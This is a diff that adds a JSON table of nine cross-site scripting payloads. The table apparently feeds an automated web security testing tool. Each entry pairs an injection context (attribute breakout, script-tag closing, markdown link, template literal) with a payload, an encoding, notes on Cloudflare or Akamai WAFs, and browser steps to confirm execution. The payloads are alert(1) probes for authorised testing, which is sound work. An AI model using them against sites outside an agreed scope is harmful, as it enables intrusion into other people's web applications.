@@ -1,0 +1,92 @@
+[
+  {
+    "bug_class": "xss",
+    "context": "html body reflection",
+    "tech": "html",
+    "waf": "none",
+    "payload": "<script>alert(1)</script>",
+    "encoding": "none",
+    "expected_signal": "alert dialog / script executes",
+    "verify": "browser eval document.title or dialog hook; screenshot DOM"
+  },
+  {
+    "bug_class": "xss",
+    "context": "attribute value double quote",
+    "tech": "html",
+    "waf": "none",
+    "payload": "\"><svg/onload=alert(1)>",
+    "encoding": "none",
+    "expected_signal": "svg fires onload after attribute breakout",
+    "verify": "browser goto, then eval typeof window.__xss or dialog handler"
+  },
+  {
+    "bug_class": "xss",
+    "context": "attribute value single quote",
+    "tech": "html",
+    "waf": "none",
+    "payload": "'><img src=x onerror=alert(1)>",
+    "encoding": "none",
+    "expected_signal": "img onerror fires",
+    "verify": "browser screenshot + eval DOM contains injected img"
+  },
+  {
+    "bug_class": "xss",
+    "context": "html body reflection",
+    "tech": "html",
+    "waf": "cloudflare",
+    "payload": "<svg/onload=alert(1)>",
+    "encoding": "url",
+    "expected_signal": "svg onload executes",
+    "verify": "browser goto and check DOM/console; if 403 use browser or research_scrape"
+  },
+  {
+    "bug_class": "xss",
+    "context": "url fragment/query reflection",
+    "tech": "html",
+    "waf": "none",
+    "payload": "javascript:alert(1)",
+    "encoding": "url",
+    "expected_signal": "javascript URI executes when clicked or navigated",
+    "verify": "browser click or goto javascript: URL while in scope"
+  },
+  {
+    "bug_class": "xss",
+    "context": "json response reflected into script",
+    "tech": "json",
+    "waf": "none",
+    "payload": "</script><script>alert(1)</script>",
+    "encoding": "none",
+    "expected_signal": "script tag closes early and new script runs",
+    "verify": "browser eval document.scripts and console"
+  },
+  {
+    "bug_class": "xss",
+    "context": "markdown rendering",
+    "tech": "markdown",
+    "waf": "none",
+    "payload": "[x](javascript:alert(1))",
+    "encoding": "none",
+    "expected_signal": "rendered link uses javascript scheme",
+    "verify": "browser links() and click"
+  },
+  {
+    "bug_class": "xss",
+    "context": "template literal context",
+    "tech": "javascript",
+    "waf": "none",
+    "payload": "${alert(1)}",
+    "encoding": "none",
+    "expected_signal": "template interpolation executes",
+    "verify": "browser eval and console capture"
+  },
+  {
+    "bug_class": "xss",
+    "context": "html body reflection",
+    "tech": "html",
+    "waf": "akamai",
+    "payload": "<img src=x onerror=alert(1)>",
+    "encoding": "html_entity",
+    "expected_signal": "entity-encoded or raw tag executes after decode",
+    "verify": "browser DOM verification"
+  }
+]
